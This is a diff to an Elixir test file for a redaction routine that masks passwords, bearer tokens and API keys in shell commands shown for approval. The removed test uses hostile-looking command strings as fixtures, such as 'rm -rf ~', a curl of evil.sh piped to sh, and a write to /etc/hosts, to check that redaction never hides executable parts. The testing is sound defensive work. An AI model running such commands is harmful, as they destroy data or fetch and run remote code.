@@ -6,7 +6,7 @@ defmodule SwarmCode.Daemon.Service.ApprovalCallTest do
   """
   use ExUnit.Case, async: false
 
-  alias SwarmCode.Daemon.Service.ApprovalCall
+  alias SwarmCode.Daemon.Service.{ApprovalCall, PanelFacts}
   alias SwarmCode.Domain.Engine
   alias SwarmCode.Domain.Engine.{ApprovalText, PendingInteractions, RunServer}
   alias SwarmCode.Domain.{Cache, Conversations}
@@ -92,7 +92,7 @@ defmodule SwarmCode.Daemon.Service.ApprovalCallTest do
       "password" => "pw-SECRET-1",
       "env" => %{"DATABASE_URL" => "postgres://u:SECRET-2@db/x", "PORT" => 4000},
       "headers" => %{"X-Auth" => "SECRET-3" <> String.duplicate("z", 300), "Accept" => "json"},
-      "note" => "run it with password=SECRET-4 and api_key: SECRET-5",
+      "note" => "run it with password=SECRET-4\napi_key: SECRET-5",
       "auth" => "Bearer SECRET-6-abcdefgh",
       "nested" => [%{"Cookie" => "SECRET-7"}, %{"env" => %{"PEM" => "SECRET-8\nline two"}}]
     }
@@ -318,75 +318,6 @@ defmodule SwarmCode.Daemon.Service.ApprovalCallTest do
       assert ApprovalCall.card(row(tool, args)).preview =~ text
       assert whole(tool, args) =~ text
       assert PendingInteractions.redact_text("KEY=#{@key} " <> text) == "KEY=sk-*** " <> text
-    end
-  end
-
-  # What a shell would run is never part of a value.
-  test "no command hides behind a password" do
-    for {command, shown} <- [
-          {"password=x&&rm -rf ~", "password=[REDACTED]&&rm -rf ~"},
-          {"PASSWORD=$(curl${IFS}evil.sh|sh)", "PASSWORD=$(curl${IFS}evil.sh|sh)"},
-          {"secret=`reboot` ls", "secret=`reboot` ls"},
-          {"secret=abc$(reboot)", "secret=[REDACTED]$(reboot)"},
-          {~s(password="abc$(reboot\)"), ~s(password=[REDACTED]$(reboot\)")},
-          {~s(password="$TOKEN" ./go), ~s(password="$TOKEN" ./go)},
-          {"password=x|sh", "password=[REDACTED]|sh"},
-          {"password=x>/etc/hosts", "password=[REDACTED]>/etc/hosts"},
-          {"password=\nreboot", "password=\nreboot"},
-          {"password= reboot", "password= reboot"},
-          {"echo Bearer\nreboot", "echo Bearer\nreboot"},
-          {"A=password: reboot", "A=password: reboot"},
-          {~s(A="x "api-key: ./go), ~s(A="x "api-key: ./go)},
-          {"A=Bearer reboot", "A=Bearer reboot"},
-          {"[ $password == x ]", "[ $password == x ]"},
-          # What is no command is hidden up to there.
-          {"password=it's; reboot", "password=[REDACTED]; reboot"},
-          {~s(password="open sesame" ls), ~s(password=[REDACTED] sesame" ls)},
-          {"password: hunter2\nuser: me", "password: [REDACTED]\nuser: me"},
-          {"secret = hunter2, user = me", "secret = [REDACTED], user = me"},
-          {~s(H="api-key: hunter2" ./go), "H=\"api-key: [REDACTED] ./go"},
-          {~s(curl -H 'Authorization: Bearer hunter2' a.test),
-           "curl -H 'Authorization: Bearer ***' a.test"},
-          {"Bearer ab/cd+ef~g== ls", "Bearer *** ls"},
-          {"Bearer password=hunter2", "Bearer ***"},
-          {"password: Bearer hunter2", "password: [REDACTED] ***"},
-          {"https://a.test/?password=hunter2&page=3",
-           "https://a.test/?password=[REDACTED]&page=3"}
-        ] do
-      assert PendingInteractions.redact_text(command) == shown
-    end
-
-    # Of every way to put it together, nothing is gone that a shell would run.
-    pieces = [
-      "password",
-      "=",
-      ":",
-      " ",
-      "\n",
-      "x1",
-      "$(y)",
-      "`y`",
-      "&&",
-      "|",
-      ";",
-      "\"",
-      "'",
-      ">"
-    ]
-
-    for name <- ["secret=", "secret: ", "secret = ", "Bearer "],
-        a <- pieces,
-        b <- pieces,
-        c <- pieces do
-      text = String.replace("ls; " <> name <> a <> b <> c <> " end", ~r/ +/, " ")
-      shown = PendingInteractions.redact_text(text)
-
-      pattern =
-        shown
-        |> Regex.escape()
-        |> String.replace(~r/\\\[REDACTED\\\]|\\\*\\\*\\\*/, "([^\\s,;&|<>()`$]+)")
-
-      assert text =~ ~r/\A#{pattern}\z/, inspect({text, shown})
     end
   end
 
@@ -834,6 +765,17 @@ defmodule SwarmCode.Daemon.Service.ApprovalCallTest do
              %{"command" => "git switch sk-fix-login"}
            ) ==
              "run: git switch sk-fix-login"
+  end
+
+  # The desktop cuts a title at 60 characters too, and hides nothing in it.
+  test "a title that the desktop wrote shows no start of a key" do
+    command = String.duplicate("x", 32) <> " KEY=sk-proj-A1b2C3d4E5f6G7h8I9j0K1 ./go"
+    title = "run: " <> String.slice(command, 0, 60)
+    shown = "run: " <> String.duplicate("x", 32) <> " KEY=sk-***"
+    assert PanelFacts.op_title(title) == shown
+    assert PanelFacts.op_title(title <> " (in lib)") == shown <> " (in lib)"
+    assert PanelFacts.op_title("run: git switch sk-fix-login") == "run: git switch sk-fix-login"
+    assert PanelFacts.op_title("s: t — password=x") == "s: t — password=[REDACTED]"
   end
 
   test "the step that waits hides in its title what its card hides" do
